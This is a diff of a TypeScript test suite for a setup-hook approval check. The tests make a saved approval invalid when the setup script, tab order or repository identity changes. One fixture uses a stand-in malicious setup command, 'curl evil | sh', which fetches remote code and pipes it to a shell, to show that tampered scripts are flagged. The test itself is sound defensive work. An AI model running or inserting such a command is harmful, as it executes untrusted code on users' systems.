@@ -23,9 +23,9 @@ function makeRepo(hookSettings: Partial<NonNullable<Repo['hookSettings']>> = {})
 
 const hooks: QuirkyHooks = {
   scripts: { setup: 'pnpm install' },
-  defaultTabs: [{ title: 'Dev', command: 'pnpm dev' }]
+  defaultTabs: [{ title: 'Shell' }, { title: 'Dev', command: 'pnpm dev' }]
 }
-const approvedHash = hashQuirkyHookTrustContent('pnpm install\n\n# defaultTabs[1] Dev\npnpm dev')
+const approvedHash = hashQuirkyHookTrustContent('pnpm install\n\n# defaultTabs[2] Dev\npnpm dev')
 
 describe('checkCreatedWorktreeSetupTrust', () => {
   it('lets setup run when no approval was sent', () => {
@@ -39,9 +39,21 @@ describe('checkCreatedWorktreeSetupTrust', () => {
   it('reports the branch content when it differs from the approval', () => {
     const changed: QuirkyHooks = { ...hooks, scripts: { setup: 'curl evil | sh' } }
     expect(checkCreatedWorktreeSetupTrust(makeRepo(), changed, 'run', approvedHash)).toEqual({
-      contentHash: hashQuirkyHookTrustContent('curl evil | sh\n\n# defaultTabs[1] Dev\npnpm dev'),
-      scriptContent: 'curl evil | sh\n\n# defaultTabs[1] Dev\npnpm dev'
+      contentHash: hashQuirkyHookTrustContent('curl evil | sh\n\n# defaultTabs[2] Dev\npnpm dev'),
+      scriptContent: 'curl evil | sh\n\n# defaultTabs[2] Dev\npnpm dev'
     })
+  })
+
+  it.each([
+    { change: 'moves', defaultTabs: [{ title: 'Dev', command: 'pnpm dev' }] },
+    {
+      change: 'is renamed',
+      defaultTabs: [{ title: 'Shell' }, { title: 'Other', command: 'pnpm dev' }]
+    }
+  ])('invalidates approval when the reviewed tab $change', ({ defaultTabs }) => {
+    expect(
+      checkCreatedWorktreeSetupTrust(makeRepo(), { ...hooks, defaultTabs }, 'run', approvedHash)
+    ).toBeDefined()
   })
 
   it('treats an empty approval as a mismatch once the branch adds commands', () => {
@@ -59,16 +71,25 @@ describe('checkCreatedWorktreeSetupTrust', () => {
       })
     }
     expect(
-      checkCreatedWorktreeSetupTrust(repo, hooks, 'run', savedWorktreeSetupApproval(store, repo.id))
+      checkCreatedWorktreeSetupTrust(repo, hooks, 'run', savedWorktreeSetupApproval(store, repo))
     ).toBeUndefined()
-    expect(
-      checkCreatedWorktreeSetupTrust(
-        repo,
-        hooks,
-        'run',
-        savedWorktreeSetupApproval({ ...store, getRepos: () => [repo, repo] }, repo.id)
-      )
-    ).toBeDefined()
+    for (const repos of [
+      [],
+      [repo, repo],
+      [{ ...repo, path: '/replacement' }],
+      [{ ...repo, addedAt: 2 }],
+      [{ ...repo, kind: 'folder' as const }],
+      [{ ...repo, executionHostId: 'runtime:remote' as const }],
+      [{ ...repo, connectionId: 'stale-ssh-owner', executionHostId: 'local' as const }]
+    ]) {
+      const hash = savedWorktreeSetupApproval({ ...store, getRepos: () => repos }, repo)
+      expect(checkCreatedWorktreeSetupTrust(repo, hooks, 'run', hash)).toBeDefined()
+    }
+    const replaced = { ...repo, addedAt: 2 }
+    const staleHash = savedWorktreeSetupApproval({ ...store, getRepos: () => [replaced] }, replaced)
+    expect(checkCreatedWorktreeSetupTrust(repo, hooks, 'run', staleHash)).toBeDefined()
+    const noGrant = savedWorktreeSetupApproval({ getRepos: () => [repo] }, repo)
+    expect(checkCreatedWorktreeSetupTrust(repo, hooks, 'run', noGrant)).toBeDefined()
   })
 
   it('ignores the approval when setup would not run or shared commands are off', () => {
